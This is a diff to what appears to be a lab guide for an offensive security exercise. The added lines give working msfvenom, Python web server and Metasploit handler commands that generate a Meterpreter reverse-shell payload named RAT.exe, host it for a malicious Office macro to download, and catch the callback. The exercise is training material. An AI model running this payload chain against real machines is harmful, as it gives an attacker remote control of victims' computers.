@@ -183,6 +183,29 @@ End Sub
 
 4. Replace the placeholder IP address (**YOUR\_ACTUAL\_IP**) with the IP address of your attack VM: `10.0.17.25`  
 5. Set up your Metasploit listener to receive the connection  
+#### Two ports, two jobs:
+* Port 80 = the download port. The macro hardcodes http://10.0.17.25:80/RAT.exe, so my web server must listen on 80 and serve a file literally named `RAT.exe`.
+* LPORT (e.g. 5555) = the callback port. This is where the running payload connects back to your handler. It has nothing to do with port 80. Your 5555 is fine here.
+#### Generate the payload named `RAT.exe` to match the macro’s URL:
+```
+msfvenom -p windows/meterpreter/reverse_tcp LHOST=10.0.17.25 LPORT=5555 -f exe -o RAT.exe
+```
+
+#### Host it on port 80 from the directory containing `RAT.exe`
+```
+python3 -m http.server 80
+```
+
+#### Start the handler in a new terminal
+```
+msfconsole -q
+use exploit/multi/handler
+set payload windows/meterpreter/reverse_tcp
+set LHOST 10.0.17.25
+set LPORT 5555
+exploit
+```
+
 6. Click the **Play button** in the VBA editor to execute the macro  
 7. Verify that a shell session is established in Metasploit  
 8. Kill the Metasploit session and restart the listener for subsequent tasks
